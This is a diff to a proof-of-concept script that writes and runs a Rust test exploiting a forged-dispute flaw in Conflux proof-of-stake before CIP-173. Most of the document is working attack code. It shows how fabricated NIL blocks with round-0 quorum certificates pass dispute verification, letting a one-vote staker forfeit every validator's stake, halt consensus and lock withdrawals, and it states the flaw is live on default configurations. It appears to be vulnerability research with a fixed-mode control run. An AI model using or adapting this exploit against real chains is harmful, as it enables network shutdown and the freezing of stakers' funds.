@@ -3,31 +3,15 @@
 # poc.sh — Single-file PoC runner for FINDING 1
 #   Conflux PoS: Forged-Dispute Stake Forfeiture (pre-CIP-173)
 #
-# What this does:
-#   1. Drops a Rust integration test into the `executor` crate that drives
-#      the REAL execution pipeline (real BLS12-381 signatures, real BCS,
-#      real PosState, real verify_dispute / forfeit_node / next_view).
-#   2. Runs it TWICE (POS_STATE_CONFIG is set-once per process):
-#        - VULNERABLE mode : shipped default config (cip173_transition_view
-#                            = u64::MAX) -> forged NIL-block disputes are
-#                            ACCEPTED -> stake forfeited -> PoS halt.
-#        - FIXED mode      : cip173_transition_view = 0 -> the identical
-#                            attack is REJECTED (control).
-#   3. Prints BEFORE / AFTER / FINAL-IMPACT snapshots for both runs.
-#
-# The attack needs NO victim key material and NO real equivocation:
-# two fabricated NIL blocks carrying round-0 QuorumCerts pass the pre-gate
-# `verify_dispute` because (a) NIL blocks skip the proposer-signature check
-# and (b) the round-0 QC fast path verifies no signatures, and (c) the
-# pre-gate branch never compares the two block ids.
+# Drops a Rust integration test into the `executor` crate that drives the REAL
+# execution pipeline (real BLS12-381 signatures via ValidatorSigner, real BCS,
+# real PosState, real verify_dispute / forfeit_node / next_view), then runs it
+# twice: VULNERABLE (shipped default, cip173 = u64::MAX) and FIXED (cip173 = 0).
 #
 # Usage:  ./poc.sh          (run from the repository root)
 # ============================================================================
 set -euo pipefail
 
-# ---------------------------------------------------------------------------
-# 0. Locate repo root and the executor crate
-# ---------------------------------------------------------------------------
 ROOT_DIR="$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)"
 EXECUTOR_DIR="$ROOT_DIR/crates/pos/consensus/executor"
 TEST_DIR="$EXECUTOR_DIR/tests"
@@ -40,9 +24,6 @@ if [[ ! -d "$EXECUTOR_DIR" ]]; then
 fi
 mkdir -p "$TEST_DIR"
 
-# ---------------------------------------------------------------------------
-# 1. Dependency check (guidance only; does not hard-fail on system libs)
-# ---------------------------------------------------------------------------
 echo "=================================================================="
 echo " [1/5] Checking toolchain"
 echo "=================================================================="
@@ -55,9 +36,6 @@ echo "    rustc : $(rustc --version)"
 echo "    note  : building diem-crypto needs OpenSSL (libssl-dev/pkg-config);"
 echo "            rocksdb needs clang/libclang. Install if the build fails."
 
-# ---------------------------------------------------------------------------
-# 2. Detect the executor crate (lib) name for the `use ...::vm::verify_dispute`
-# ---------------------------------------------------------------------------
 CRATE_NAME="$(awk -F\" '/^name[[:space:]]*=/{print $2; exit}' "$EXECUTOR_DIR/Cargo.toml" | tr '-' '_')"
 CRATE_NAME="${CRATE_NAME:-executor}"
 echo ""
@@ -65,9 +43,6 @@ echo "=================================================================="
 echo " [2/5] Executor crate name resolved to: '$CRATE_NAME'"
 echo "=================================================================="
 
-# ---------------------------------------------------------------------------
-# 3. Write the Rust PoC (real crypto + real state machine)
-# ---------------------------------------------------------------------------
 echo ""
 echo "=================================================================="
 echo " [3/5] Writing Rust PoC -> $TEST_FILE"
@@ -77,6 +52,8 @@ cat > "$TEST_FILE" <<'RUST_EOF'
 //! LOCAL PoC — Conflux PoS: FORGED-DISPUTE STAKE FORFEITURE (Finding 1)
 //! ============================================================================
 //! Drives the REAL execution pipeline with REAL BLS/BCS. No stubs, no mocks.
+//! Keys are generated with ValidatorSigner::random (the repo's own helper),
+//! and the attacker signs with signer.sign(&raw) — a genuine BLS signature.
 //!
 //! Chain of calls reproduced exactly as a validator runs them:
 //!   check_signature -> validate_dispute_simple -> verify_dispute
@@ -86,13 +63,10 @@ cat > "$TEST_FILE" <<'RUST_EOF'
 //! Run twice (POS_STATE_CONFIG is set-once per process):
 //!   POC_CIP173_VIEW=max cargo test --test dispute_forfeit_poc -- --nocapture
 //!   POC_CIP173_VIEW=0   cargo test --test dispute_forfeit_poc -- --nocapture
-use std::{collections::BTreeMap, convert::TryFrom};
+use std::collections::BTreeMap;
 
 use consensus_types::{block::Block, quorum_cert::QuorumCert, vote_data::VoteData};
-use diem_crypto::{
-    hash::{CryptoHash, HashValue},
-    PrivateKey,
-};
+use diem_crypto::hash::{CryptoHash, HashValue};
 use diem_types::{
     account_address::{from_consensus_public_key, AccountAddress},
     block_info::{BlockInfo, PivotBlockDecision},
@@ -102,11 +76,9 @@ use diem_types::{
         pos_state_config::{PosStateConfig, PosStateConfigTrait, POS_STATE_CONFIG},
         NodeID, PosState, UnlockEvent,
     },
-    transaction::{ConflictSignature, DisputePayload, RawTransaction},
-    validator_config::{
-        ConsensusPrivateKey, ConsensusPublicKey, ConsensusVRFPrivateKey,
-        ConsensusVRFPublicKey,
-    },
+    transaction::{ConflictSignature, DisputePayload, RawTransaction, SignedTransaction},
+    validator_config::{ConsensusPublicKey, ConsensusVRFPublicKey},
+    validator_signer::ValidatorSigner,
 };
 
 use EXECUTOR_CRATE_PLACEHOLDER::vm::verify_dispute;
@@ -126,45 +98,28 @@ const ATTACK_VIEW: u64 = 100; // term 1, epoch 2
 const NEXT_TERM_VIEW: u64 = 120; // term 2 boundary -> new committee
 const RETIRE_VIEW: u64 = 121;
 
-fn bls_key(seed: u8) -> ConsensusPrivateKey {
-    let mut b = [0u8; 32];
-    b[0] = 0x01;
-    b[31] = seed;
-    ConsensusPrivateKey::try_from(&b[..]).expect("valid BLS scalar")
-}
-fn vrf_key(seed: u8) -> ConsensusVRFPrivateKey {
-    let mut b = [0u8; 32];
-    b[31] = seed;
-    ConsensusVRFPrivateKey::try_from(&b[..]).expect("valid VRF scalar")
-}
-
+#[derive(Clone)]
 struct Actor {
     name: String,
-    sk: ConsensusPrivateKey,
     pk: ConsensusPublicKey,
     vrf_pk: ConsensusVRFPublicKey,
     addr: AccountAddress,
 }
-fn actor(name: &str, seed: u8) -> Actor {
-    let sk = bls_key(seed);
-    let pk = sk.public_key();
-    let vrf_pk = vrf_key(seed).public_key();
+
+/// Generate a valid BLS + VRF keypair using the repo's own helper.
+fn make_actor(name: &str, seed: u8) -> (Actor, ValidatorSigner) {
+    let signer = ValidatorSigner::random([seed; 32]);
+    let pk = signer.public_key();
+    let vrf_pk = signer.vrf_public_key().expect("vrf public key");
     let addr = from_consensus_public_key(&pk, &vrf_pk);
-    Actor { name: name.into(), sk, pk, vrf_pk, addr }
+    (Actor { name: name.into(), pk, vrf_pk, addr }, signer)
 }
 
 /// Round-0 QuorumCert: `QuorumCert::verify` short-circuits on round 0 and
 /// checks NO signatures. This is the bypass the fabricated NIL blocks ride on.
 fn round0_qc(epoch: u64, tag: u8) -> QuorumCert {
     let bi = BlockInfo::new(
-        epoch,
-        0,
-        HashValue::new([tag; 32]),
-        HashValue::zero(),
-        0,
-        0,
-        None,
-        None,
+        epoch, 0, HashValue::new([tag; 32]), HashValue::zero(), 0, 0, None, None,
     );
     let vd = VoteData::new(bi.clone(), bi.clone());
     let li = LedgerInfo::new(bi, vd.hash());
@@ -179,15 +134,8 @@ fn banner(s: &str) {
 
 fn snapshot(state: &PosState, actors: &[Actor], title: &str) {
     banner(title);
-    println!(
-        "  view = {}    epoch = {}",
-        state.current_view(),
-        state.epoch_state().epoch
-    );
-    println!(
-        "  {:<13}{:>12}{:>12}{:>12}{:>14}",
-        "actor", "available", "unlocked", "forfeited", "exempt"
-    );
+    println!("  view = {}    epoch = {}", state.current_view(), state.epoch_state().epoch);
+    println!("  {:<13}{:>12}{:>12}{:>12}{:>14}", "actor", "available", "unlocked", "forfeited", "exempt");
     println!("  {}", "-".repeat(63));
     for a in actors {
         let ls = state.account_node_data(a.addr).unwrap().lock_status();
@@ -206,20 +154,15 @@ fn snapshot(state: &PosState, actors: &[Actor], title: &str) {
     let v = state.epoch_state().verifier();
     println!(
         "\n  ACTIVE COMMITTEE: members = {}   total_power = {}   quorum = {}",
-        v.len(),
-        v.total_voting_power(),
-        v.quorum_voting_power()
+        v.len(), v.total_voting_power(), v.quorum_voting_power()
     );
 }
 
 /// Advance the chain one view at a time via next_view() (exactly as the
 /// executor does). Returns (epoch_changes, unlock_events_for_watch).
-fn advance(
-    state: &mut PosState,
-    target: u64,
-    watch: AccountAddress,
-    verbose: bool,
-) -> (Vec<(u64, u64, usize, u64)>, usize) {
+fn advance(state: &mut PosState, target: u64, watch: AccountAddress, verbose: bool)
+    -> (Vec<(u64, u64, usize, u64)>, usize)
+{
     let mut epochs = vec![];
     let mut unlocks = 0usize;
     while state.current_view() < target {
@@ -227,9 +170,7 @@ fn advance(
         for ev in state.get_unlock_events() {
             if *ev.key() == UnlockEvent::event_key() {
                 if let Ok(u) = UnlockEvent::from_bytes(ev.event_data()) {
-                    if u.node_id == watch {
-                        unlocks += 1;
-                    }
+                    if u.node_id == watch { unlocks += 1; }
                 }
             }
         }
@@ -239,10 +180,7 @@ fn advance(
             if verbose {
                 println!(
                     "    [epoch change] view={:<5} epoch={:<3} committee_members={:<3} total_power={}",
-                    state.current_view(),
-                    es.epoch,
-                    v.len(),
-                    v.total_voting_power()
+                    state.current_view(), es.epoch, v.len(), v.total_voting_power()
                 );
             }
         }
@@ -252,106 +190,60 @@ fn advance(
 
 #[test]
 fn dispute_forfeit_poc() {
-    // ---- configuration -----------------------------------------------------
-    let cip173: u64 = match std::env::var("POC_CIP173_VIEW")
-        .unwrap_or_else(|_| "max".into())
-        .as_str()
-    {
+    let cip173: u64 = match std::env::var("POC_CIP173_VIEW").unwrap_or_else(|_| "max".into()).as_str() {
         "max" => M,
         other => other.parse().expect("POC_CIP173_VIEW must be 'max' or a u64"),
     };
     let vulnerable = cip173 == M;
 
-    POS_STATE_CONFIG
-        .set(PosStateConfig::new(
-            ROUND_PER_TERM,
-            TERM_MAX_SIZE,
-            TERM_ELECTED_SIZE,
-            IN_QUEUE,
-            OUT_QUEUE,
-            M, 0, 0, // cip99 inert
-            M, M, // nonce limit inert
-            M, 0, 0, ROUND_PER_TERM, // cip136 inert
-            M, // cip156_transition_view = default -> FreezeWithdrawable
-            M, // cip156_dispute_locked_views = default
-            cip173,
-        ))
-        .expect("POS_STATE_CONFIG set once");
+    POS_STATE_CONFIG.set(PosStateConfig::new(
+        ROUND_PER_TERM, TERM_MAX_SIZE, TERM_ELECTED_SIZE, IN_QUEUE, OUT_QUEUE,
+        M, 0, 0,          // cip99 inert
+        M, M,             // nonce limit inert
+        M, 0, 0, ROUND_PER_TERM, // cip136 inert
+        M,                // cip156_transition_view = default -> FreezeWithdrawable
+        M,                // cip156_dispute_locked_views = default
+        cip173,
+    )).expect("POS_STATE_CONFIG set once");
 
     banner("Conflux PoS — FORGED-DISPUTE STAKE FORFEITURE (Finding 1)");
-    println!(
-        "  mode                        : {}",
-        if vulnerable { "VULNERABLE (pre-CIP-173, shipped default)" } else { "FIXED (CIP-173 active)" }
-    );
-    println!(
-        "  pos_cip173_transition_view  : {}",
-        if cip173 == M { "u64::MAX (never activates)".to_string() } else { cip173.to_string() }
-    );
+    println!("  mode                        : {}",
+        if vulnerable { "VULNERABLE (pre-CIP-173, shipped default)" } else { "FIXED (CIP-173 active)" });
+    println!("  pos_cip173_transition_view  : {}",
+        if cip173 == M { "u64::MAX (never activates)".to_string() } else { cip173.to_string() });
     println!("  pos_cip156_transition_view  : u64::MAX  =>  forfeit rule = FreezeWithdrawable");
     println!("  round_per_term              : {}", ROUND_PER_TERM);
     println!("  out_queue_locked_views      : {}", OUT_QUEUE);
 
     // ---- NORMAL FLOW: genesis committee + attacker registration -----------
     banner("STEP 1 — NORMAL FLOW: genesis committee + attacker registers (min stake)");
-    let victims: Vec<Actor> = (0..NUM_VALIDATORS)
-        .map(|i| actor(&format!("validator{}", i + 1), (i + 1) as u8))
-        .collect();
-    let attacker = actor("attacker", 200);
+    let mut victims = Vec::new();
+    for i in 0..NUM_VALIDATORS {
+        let (a, _signer) = make_actor(&format!("validator{}", i + 1), (i + 1) as u8);
+        victims.push(a);
+    }
+    let (attacker, attacker_signer) = make_actor("attacker", 200);
 
-    let initial_nodes: Vec<(NodeID, u64)> = victims
-        .iter()
-        .map(|a| (NodeID::new(a.pk.clone(), a.vrf_pk.clone()), VOTES))
-        .collect();
+    let initial_nodes: Vec<(NodeID, u64)> = victims.iter()
+        .map(|a| (NodeID::new(a.pk.clone(), a.vrf_pk.clone()), VOTES)).collect();
     let initial_committee: Vec<(AccountAddress, u64)> =
         victims.iter().map(|a| (a.addr, VOTES)).collect();
 
     let mut state = PosState::new(
-        vec![0u8; 32],
-        initial_nodes,
-        initial_committee,
-        PivotBlockDecision::default(),
+        vec![0u8; 32], initial_nodes, initial_committee, PivotBlockDecision::default(),
     );
-    // Attacker joins through the same permissionless events PoW staking produces.
-    state
-        .register_node(NodeID::new(attacker.pk.clone(), attacker.vrf_pk.clone()))
+    state.register_node(NodeID::new(attacker.pk.clone(), attacker.vrf_pk.clone()))
         .expect("register attacker");
-    state
-        .update_voting_power(&attacker.addr, 1)
-        .expect("attacker stake");
-    println!(
-        "  {} validators staked {} votes each ({} CFX each)",
-        NUM_VALIDATORS,
-        VOTES,
-        VOTES * 1000
-    );
-    println!(
-        "  attacker registered with 1 vote ({} CFX). No proposer/operator role.",
-        1000
-    );
+    state.update_voting_power(&attacker.addr, 1).expect("attacker stake");
+    println!("  {} validators staked {} votes each ({} CFX each)", NUM_VALIDATORS, VOTES, VOTES * 1000);
+    println!("  attacker registered with 1 vote ({} CFX). No proposer/operator role.", 1000);
 
     advance(&mut state, ATTACK_VIEW, victims[0].addr, true);
 
-    let mut all: Vec<Actor> = Vec::new();
-    for a in &victims {
-        all.push(Actor {
-            name: a.name.clone(),
-            sk: bls_key(0),
-            pk: a.pk.clone(),
-            vrf_pk: a.vrf_pk.clone(),
-            addr: a.addr,
-        });
-    }
-    all.push(Actor {
-        name: "attacker".into(),
-        sk: bls_key(0),
-        pk: attacker.pk.clone(),
-        vrf_pk: attacker.vrf_pk.clone(),
-        addr: attacker.addr,
-    });
-
+    let mut all = victims.clone();
+    all.push(attacker.clone());
     snapshot(&state, &all, "BEFORE EXPLOIT — healthy chain");
-    let before_power = state.epoch_state().verifier().total_voting_power();
-    assert_eq!(before_power, (NUM_VALIDATORS as u64) * VOTES);
+    assert_eq!(state.epoch_state().verifier().total_voting_power(), (NUM_VALIDATORS as u64) * VOTES);
 
     // ---- ATTACK: one ordinary Dispute tx per victim ------------------------
     banner("STEP 2 — ATTACK: one Dispute tx per victim, evidence = 2 FABRICATED NIL blocks");
@@ -375,27 +267,20 @@ fn dispute_forfeit_poc() {
             )),
         };
 
-        // (a) mempool admission — attacker signs with its OWN key
-        let signed = RawTransaction::new_dispute(attacker.addr, payload.clone())
-            .sign(&attacker.sk)
-            .expect("attacker signs")
-            .into_inner();
-        assert!(
-            state.validate_dispute_simple(&attacker.addr, &attacker.pk).is_none(),
-            "mempool must admit a registered sender"
-        );
+        // (a) attacker signs with its OWN key (genuine BLS signature)
+        let raw = RawTransaction::new_dispute(attacker.addr, payload.clone());
+        let sig = attacker_signer.sign(&raw);
+        let signed = SignedTransaction::new(raw, attacker.pk.clone(), sig);
+        assert!(state.validate_dispute_simple(&attacker.addr, &attacker.pk).is_none(),
+            "mempool must admit a registered sender");
         // (b) real BLS signature verification
-        signed.check_signature().expect("real BLS signature verifies");
+        let _checked = signed.check_signature().expect("real BLS signature verifies");
 
         // (c) execute-time evidence verification  <- THE VULNERABLE GATE
         match verify_dispute(&payload, view) {
-            None => {
-                println!("  {:<12} mempool=OK sig=OK verify_dispute=None  ->  REJECTED", v.name);
-            }
+            None => println!("  {:<12} mempool=OK sig=OK verify_dispute=None  ->  REJECTED", v.name),
             Some(offense_epoch) => {
-                // (d) execute-time state validation
                 state.validate_dispute(&payload, offense_epoch).expect("validate_dispute");
-                // (e) event emission + decoding, exactly as process_vm_outputs does
                 let event = if POS_STATE_CONFIG.cip173_active(view) {
                     payload.to_event_v2(offense_epoch)
                 } else {
@@ -403,13 +288,9 @@ fn dispute_forfeit_poc() {
                 };
                 let (node_id, off) = decode_dispute_event(&event).unwrap().unwrap();
                 assert_eq!(node_id, v.addr);
-                // (f) apply the penalty
                 state.forfeit_node(&node_id, off).expect("forfeit");
                 accepted += 1;
-                println!(
-                    "  {:<12} mempool=OK sig=OK verify_dispute=Some({})  ->  FORFEITED",
-                    v.name, offense_epoch
-                );
+                println!("  {:<12} mempool=OK sig=OK verify_dispute=Some({})  ->  FORFEITED", v.name, offense_epoch);
             }
         }
     }
@@ -439,10 +320,7 @@ fn dispute_forfeit_poc() {
     banner("STEP 3 — NEXT TERM BOUNDARY: can the chain still form a quorum?");
     let (eps, _) = advance(&mut state, NEXT_TERM_VIEW, victims[0].addr, true);
     let last = eps.last().expect("a new epoch must start at the term boundary");
-    println!(
-        "\n  new epoch {}  ->  committee_members = {}   total_power = {}",
-        last.1, last.2, last.3
-    );
+    println!("\n  new epoch {}  ->  committee_members = {}   total_power = {}", last.1, last.2, last.3);
     if vulnerable {
         assert_eq!(last.2, 0, "committee must be empty");
         assert_eq!(last.3, 0, "total voting power must be 0");
@@ -458,12 +336,8 @@ fn dispute_forfeit_poc() {
     advance(&mut state, RETIRE_VIEW, victims[0].addr, false);
     state.retire_node(&victims[0].addr, VOTES).expect("victim requests withdrawal");
     let exit = state.current_view() + OUT_QUEUE;
-    println!(
-        "  validator1 requests withdrawal of {} votes at view {}  (maturity = {})",
-        VOTES,
-        state.current_view(),
-        exit
-    );
+    println!("  validator1 requests withdrawal of {} votes at view {}  (maturity = {})",
+        VOTES, state.current_view(), exit);
     println!("  advancing {} views (the real lock period)...", exit - state.current_view());
     let (_, unlocks) = advance(&mut state, exit, victims[0].addr, false);
 
@@ -485,7 +359,6 @@ fn dispute_forfeit_poc() {
         println!("\n  >>> Withdrawal released normally.");
     }
 
-    // ---- VERDICT -----------------------------------------------------------
     banner("VERDICT");
     if vulnerable {
         println!("  attacker cost      : {} CFX stake + {} ordinary transactions", 1000, NUM_VALIDATORS);
@@ -502,13 +375,9 @@ fn dispute_forfeit_poc() {
 }
 RUST_EOF
 
-# substitute the real crate name into the `use ...::vm::verify_dispute` line
 sed -i.bak "s/EXECUTOR_CRATE_PLACEHOLDER/${CRATE_NAME}/g" "$TEST_FILE" && rm -f "$TEST_FILE.bak"
 echo "    written. crate reference -> ${CRATE_NAME}::vm::verify_dispute"
 
-# ---------------------------------------------------------------------------
-# 4. Run VULNERABLE mode (shipped default config)
-# ---------------------------------------------------------------------------
 echo ""
 echo "=================================================================="
 echo " [4/5] RUN 1/2 — VULNERABLE (cip173_transition_view = u64::MAX)"
@@ -521,9 +390,6 @@ mkdir -p "$OUT_DIR"
         -- --nocapture --test-threads=1
 ) 2>&1 | tee "$OUT_DIR/vulnerable.txt"
 
-# ---------------------------------------------------------------------------
-# 5. Run FIXED mode (CIP-173 active) — the control
-# ---------------------------------------------------------------------------
 echo ""
 echo "=================================================================="
 echo " [5/5] RUN 2/2 — FIXED (cip173_transition_view = 0)"
@@ -534,9 +400,6 @@ echo "=================================================================="
         -- --nocapture --test-threads=1
 ) 2>&1 | tee "$OUT_DIR/fixed.txt"
 
-# ---------------------------------------------------------------------------
-# 6. Summary
-# ---------------------------------------------------------------------------
 echo ""
 echo "=================================================================="
 echo " SUMMARY"
@@ -548,9 +411,7 @@ echo " --- verdict lines ---"
 grep -h "RESULT" "$OUT_DIR/vulnerable.txt" "$OUT_DIR/fixed.txt" || true
 echo ""
 echo " Interpretation:"
-echo "   * RUN 1 shows a registered staker (1 vote) forfeiting the ENTIRE"
-echo "     committee with forged NIL-block disputes -> quorum=0 -> PoS HALT,"
-echo "     and withdrawal signals suppressed forever (funds unreleasable)."
-echo "   * RUN 2 shows the identical attack REJECTED once CIP-173 is active."
-echo "   * The bug is live TODAY on any chain whose cip173_transition_view is"
-echo "     unscheduled (default u64::MAX), which is exactly the shipped config."
+echo "   * RUN 1: a registered staker (1 vote) forfeits the ENTIRE committee"
+echo "     with forged NIL-block disputes -> quorum=0 -> PoS HALT, and"
+echo "     withdrawal signals suppressed forever (funds unreleasable)."
+echo "   * RUN 2: identical attack REJECTED once CIP-173 is active."
